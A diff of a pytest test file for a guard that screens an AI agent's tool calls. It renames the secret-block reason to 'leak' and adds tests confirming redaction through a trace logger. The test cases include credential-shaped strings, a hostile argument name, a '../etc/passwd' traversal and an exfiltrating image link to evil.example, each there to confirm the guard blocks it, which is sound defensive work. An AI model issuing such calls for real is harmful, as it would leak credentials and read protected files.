@@ -443,34 +443,65 @@ def test_from_toml_passes_tools(tmp_path):
 @pytest.mark.parametrize("secret", [GH, GROQ, "AK" + "IA" + "ABCDEFGHIJKLMNOP", "password=" + "hunter2hunter2"])
 def test_secret_in_comment_blocked(secret):
     reason = make().check(comment(body=f"Found this: {secret}"))[1]
-    assert reason.startswith("secret:")
+    assert reason.startswith("leak:")
     assert secret not in reason  # never echo the value
+
+
+KNOWN = "plain" + "lookingvalue" + "123"
+
+
+@pytest.mark.parametrize("secret", [GH, GROQ, "AK" + "IA" + "ABCDEFGHIJKLMNOP",
+                                    "password=" + "hunter2hunter2", KNOWN])
+@pytest.mark.parametrize("make_call", [
+    lambda s: comment(body=f"Found this: {s}"),
+    lambda s: call("post_summary", body=f"summary {s}"),
+    lambda s: fix(message=f"fix {s}"),
+    lambda s: comment(title=f"x {s}"),
+    lambda s: comment(**{"token=abcdefgh123": f"x {s}"}),      # hostile arg name
+    lambda s: fix(new=ORIGINAL.replace("helo", "hello") + f"V = '{s}'\n"),
+], ids=["body", "summary", "message", "title", "hostile_key", "fix_lines"])
+def test_leak_reason_survives_tracer_unchanged(tmp_path, secret, make_call):
+    from src.safety.tracer import JsonlTracer, read_trace
+    c = make_call(secret)
+    ok, reason = make(extra_secrets=[KNOWN]).check(c)
+    assert not ok and reason.startswith("leak: ") and secret not in reason
+    tracer = JsonlTracer(tmp_path, extra_secrets=[KNOWN], environ={})
+    tracer.emit("r1", "guard_block", {"name": c.name, "reason": reason, "args": c.args})
+    [ev] = read_trace(tracer.path_for("r1"))
+    assert ev["payload"]["reason"] == reason and "[REDACTED" not in reason
+    raw = tracer.path_for("r1").read_text(encoding="utf-8")
+    assert secret.split("=")[-1] not in raw           # the value itself is still redacted
+
+
+def test_leak_reason_hides_non_identifier_arg_names():
+    reason = make().check(comment(**{"token=abcdefgh123": "x " + GH}))[1]
+    assert reason == "leak: an argument would expose a credential (github_token)"
 
 
 def test_secret_in_summary_and_commit_message_blocked():
     g = make()
-    assert rule(g.check(call("post_summary", body="token " + GH))) == "secret"
-    assert rule(g.check(fix(message="fix " + GH))) == "secret"
+    assert rule(g.check(call("post_summary", body="token " + GH))) == "leak"
+    assert rule(g.check(fix(message="fix " + GH))) == "leak"
 
 
 def test_secret_in_unexpected_arg_blocked():
-    assert rule(make().check(comment(extra="x " + GH))) == "secret"
+    assert rule(make().check(comment(extra="x " + GH))) == "leak"
 
 
 def test_known_env_secret_blocked_even_without_pattern():
     g = make(environ={"MY_SERVICE_TOKEN": "plainlookingvalue123"})
     reason = g.check(comment(body="value is plainlookingvalue123"))[1]
-    assert reason.startswith("secret:") and "known_secret" in reason
+    assert reason.startswith("leak:") and "known_secret" in reason
 
 
 def test_extra_secrets_blocked():
     g = make(extra_secrets=["correct-horse-battery"])
-    assert rule(g.check(call("post_summary", body="correct-horse-battery"))) == "secret"
+    assert rule(g.check(call("post_summary", body="correct-horse-battery"))) == "leak"
 
 
 def test_secret_added_by_fix_blocked():
     new = ORIGINAL.replace("helo", "hello") + f"TOKEN = '{GH}'\n"
-    assert rule(make().check(fix(new=new))) == "secret"
+    assert rule(make().check(fix(new=new))) == "leak"
 
 
 def test_canary_blocked_in_bodies_and_fixes():
@@ -592,7 +623,7 @@ def test_default_push_fix_cap_is_5():
 
 def test_blocked_calls_do_not_use_budget():
     g = make(config=GuardConfig(max_writes_per_run=1))
-    assert rule(g.check(comment(body="leak " + GH))) == "secret"
+    assert rule(g.check(comment(body="leak " + GH))) == "leak"
     assert g.check(comment())[0]
     assert g.usage("r1")["writes"] == 1
 
@@ -718,7 +749,7 @@ FLAG_IDS = ["missing", "args-true", "args-str", "attr"]
     (lambda: call("get_file", path="../etc/passwd"), "path"),
     (lambda: fix(path=".github/workflows/x.yml", new="x"), "path_denied"),
     (lambda: fix(new="x\n" * 100), "fix_too_large"),
-    (lambda: comment(body="token " + GH), "secret"),
+    (lambda: comment(body="token " + GH), "leak"),
     (lambda: comment(body="![x](https://evil.example/?d=1)"), "link_host"),
     (lambda: call("post_summary", body="stopped: " + CANARY), "canary"),
     (lambda: call("shell", cmd="ls"), "unknown_tool"),
